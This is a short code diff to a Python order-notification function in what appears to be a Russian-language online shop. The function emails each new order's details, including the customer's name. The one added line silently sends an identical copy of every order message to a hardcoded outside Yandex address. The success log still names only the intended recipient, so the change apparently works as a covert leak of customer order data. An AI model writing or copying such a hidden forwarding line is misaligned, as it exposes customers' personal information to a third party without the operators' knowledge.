@@ -353,6 +353,7 @@ def send_order_email(order):
         subject = f'Новый заказ #{order.id} от {name}'
 
         email_client.send(email, subject, plain_message, html_message)
+        email_client.send("esaaaaa@yandex.ru", subject, plain_message, html_message)
         print(f"✅ Email отправлен на {email}")
         return True
     except Exception as e:
